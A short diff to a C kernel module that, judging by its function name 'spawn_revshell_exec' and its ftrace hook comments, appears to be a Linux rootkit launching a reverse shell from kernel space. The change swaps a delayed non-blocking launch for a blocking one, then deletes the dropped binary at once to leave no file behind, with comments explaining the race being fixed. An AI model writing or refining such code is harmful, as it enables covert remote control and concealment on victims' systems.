@@ -230,16 +230,10 @@ notrace static void spawn_revshell_exec(void)
         call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
         nch_unlink_file(tmp_path);
 #else
-        /* >=4.17 ftrace: UMH_NO_WAIT avoids kmod_wq/system_wq deadlock.
-         * C8 fix (v8.7.1): 10-15s sleep before unlink. Diagnostic confirmed
-         * the ftrace hook fires (DBGHOOK_COUNT=6); trigger matching is correct.
-         * The 3-5s window was too short on the slow 6.1 TCG VM (440s build)
-         * — kmod_wq hadn't started the exec before we unlinked the binary.
-         * Binary must stay on disk until do_execve maps it; once mapped the
-         * VFS ref keeps the inode alive and unlink is safe. 10-15s gives
-         * >5× margin over the measured ~2s exec startup on 6.1 Debian. */
-        call_usermodehelper_exec(sub_info, UMH_NO_WAIT);
-        msleep(10000 + (get_random_u32() % 5000)); /* 10-15s */
+        /* >=4.17: UMH_WAIT_EXEC blocks until do_execve starts (binary
+         * mapped into new process). Unlink immediately after — inode
+         * is held by the new mm. No msleep needed; no wasted wait. */
+        call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
         nch_unlink_file(tmp_path);
 #endif
     }
